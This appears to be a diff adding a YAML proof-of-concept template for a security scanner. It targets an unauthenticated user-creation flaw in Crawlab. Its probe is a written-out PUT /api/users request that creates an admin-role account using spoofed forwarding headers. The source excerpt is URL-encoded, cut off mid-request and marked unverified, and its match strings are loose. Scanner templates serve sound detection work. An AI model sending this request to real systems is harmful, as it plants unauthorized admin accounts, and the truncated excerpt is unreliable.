@@ -1,0 +1,137 @@
+Id:
+VulnIde: 'vuln-Tss-19041'
+Name: 'Crawlab users 任意用户添加漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: PUT
+    Url: '/api/users'
+    Headers: |-
+      Accept: application/json, text/plain, */*
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/96.0.4664.93 Safari/537.36
+      Content-Type: application/json;charset=UTF-8
+      Cookie: Hm_lvt_c35e3a563a06caee2524902c81975add=1639222117,1639278935; Hm_lpvt_c35e3a563a06caee2524902c81975add=1639278935
+      x-forwarded-for: 127.0.0.1
+      x-originating-ip: 127.0.0.1
+      x-remote-ip: 127.0.0.1
+      x-remote-addr: 127.0.0.1
+    PostData: |-
+      {"username":"testppp","password":"testppp","role":"admin","email":"testppp@qq.com"}
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      login success
+      登录成功
+      admin admin
+      HTTP/1.1 200
+      token
+      session
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-287'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Crawlab users 任意用户添加漏洞
+  
+  【复现要点（语料节选）】
+  %3Ch1%3ECrawlab users 任意用户添加漏洞%3C/h1%3E
+  %3Ch2%3E漏洞描述%3C/h2%3E
+  %3Cp%3ECrawlab users 的 api 存在任意用户添加，且添加为未授权接口，可通过添加后在后台进一步攻击%3C/p%3E
+  %3Ch2%3E漏洞影响%3C/h2%3E
+  %3Cpre class="brush:bash;toolbar:false"%3ECrawlab v0.0.1
+  %3C/pre%3E
+  %3Ch2%3E网络测绘%3C/h2%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Etitle="Crawlab"
+  %3C/pre%3E
+  %3Ch2%3E漏洞复现%3C/h2%3E
+  %3Cp%3E登录页面%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250414/1744602212500285.png" alt="image"%3E%3C/p%3E
+  %3Cp%3E首先查看路由位置 main.go 文件%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250414/1744602213917161.png" alt="image"%3E%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EanonymousGrou 中为匿名可调用方法
+  authGroup 中为认证可调用方法
+  %3C/pre%3E
+  %3Cp%3E可以看到 Putuser方法为添加用户，但存在匿名调用%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250414/1744602213655348.png" alt="image"%3E%3C/p%3E
+  %3Cp%3E根据字段生成添加用户的请求%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EPUT /api/users HTTP/1.1
+  Host: 
+  Content-Length: 83
+  Accept: application/json, text/plain, */*
+  User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/96.0.4664.93 Safari/537.36
+  Content-Type: application/json;charset=UTF-8
+  Accept-Encoding: gzip, deflate
+  Ac
+  
+  【判定依据】响应出现登录/授权成功特征即判定。
+  【语料来源】xsssql（xsssql/aid-48995）
+Solution: |-
+  删除/禁用默认与弱口令账户，强制强密码策略；未登录接口做会话校验与权限最小化。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=148995
+  https://poc.xsssql.com/ueditor/php/upload/image/20250414/1744602212500285.png
+  https://poc.xsssql.com/ueditor/php/upload/image/20250414/1744602213917161.png
+  https://poc.xsssql.com/ueditor/php/upload/image/20250414/1744602213655348.png
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Crawlab users 任意用户添加漏洞
+    Description: |
+      【语料描述】Crawlab users 任意用户添加漏洞
+      
+      【复现要点（语料节选）】
+      %3Ch1%3ECrawlab users 任意用户添加漏洞%3C/h1%3E
+      %3Ch2%3E漏洞描述%3C/h2%3E
+      %3Cp%3ECrawlab users 的 api 存在任意用户添加，且添加为未授权接口，可通过添加后在后台进一步攻击%3C/p%3E
+      %3Ch2%3E漏洞影响%3C/h2%3E
+      %3Cpre class="brush:bash;toolbar:false"%3ECrawlab v0.0.1
+      %3C/pre%3E
+      %3Ch2%3E网络测绘%3C/h2%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Etitle="Crawlab"
+      %3C/pre%3E
+      %3Ch2%3E漏洞复现%3C/h2%3E
+      %3Cp%3E登录页面%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250414/1744602212500285.png" alt="image"%3E%3C/p%3E
+      %3Cp%3E首先查看路由位置 main.go 文件%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250414/1744602213917161.png" alt="image"%3E%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EanonymousGrou 中为匿名可调用方法
+      authGroup 中为认证可调用方法
+      %3C/pre%3E
+      %3Cp%3E可以看到 Putuser方法为添加用户，但存在匿名调用%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250414/1744602213655348.png" alt="image"%3E%3C/p%3E
+      %3Cp%3E根据字段生成添加用户的请求%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPUT /api/users HTTP/1.1
+      Host: 
+      Content-Length: 83
+      Accept: application/json, text/plain, */*
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/96.0.4664.93 Safari/537.36
+      Content-Type: application/json;charset=UTF-8
+      Accept-Encoding: gzip, deflate
+      Ac
+      
+      【判定依据】响应出现登录/授权成功特征即判定。
+      【语料来源】xsssql（xsssql/aid-48995）
+    Solution: |
+      删除/禁用默认与弱口令账户，强制强密码策略；未登录接口做会话校验与权限最小化。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Authentication Bypass / Unauthorized Access (xsssql aid-48995)
+    Description: |
+      [Corpus] Authentication Bypass / Unauthorized Access in the component described by the article (aid-48995). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Remove or disable default and weak credentials, enforce strong password policy; require session validation and least privilege on unauthenticated endpoints.
+    AffectedProducts: ""
